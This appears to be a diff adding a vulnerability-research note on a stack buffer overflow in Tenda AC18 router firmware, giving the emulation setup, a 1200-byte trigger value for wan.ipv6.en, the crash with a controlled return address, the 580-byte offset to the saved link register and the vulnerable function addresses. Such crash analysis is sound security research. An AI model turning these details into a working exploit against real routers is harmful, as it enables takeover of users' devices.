@@ -1,0 +1,10 @@
+Tenda AC18 V15.03.05.19(6318) - formGetPortStatus GetValue overflow
+Vendor httpd under qemu-arm-static; libCfm GetValue stubbed to the analysed
+original (0x3a38 -> 0x3c78 strcpy, no destination bound).
+
+control  wan.ipv6.en = "0"        -> getPortStatus 200, httpd alive
+trigger  wan.ipv6.en = 1200 x A   -> getPortStatus 200, httpd dead
+         --- SIGSEGV {si_signo=SIGSEGV, si_code=1, si_addr=0x41414140} ---
+
+stack: buffer fp-0x244 (0x100 cleared), saved lr at fp = 580 bytes away
+sink:  formGetPortStatus 0x56a74; GetValue at 0x56ce8; libCfm strcpy 0x3c78
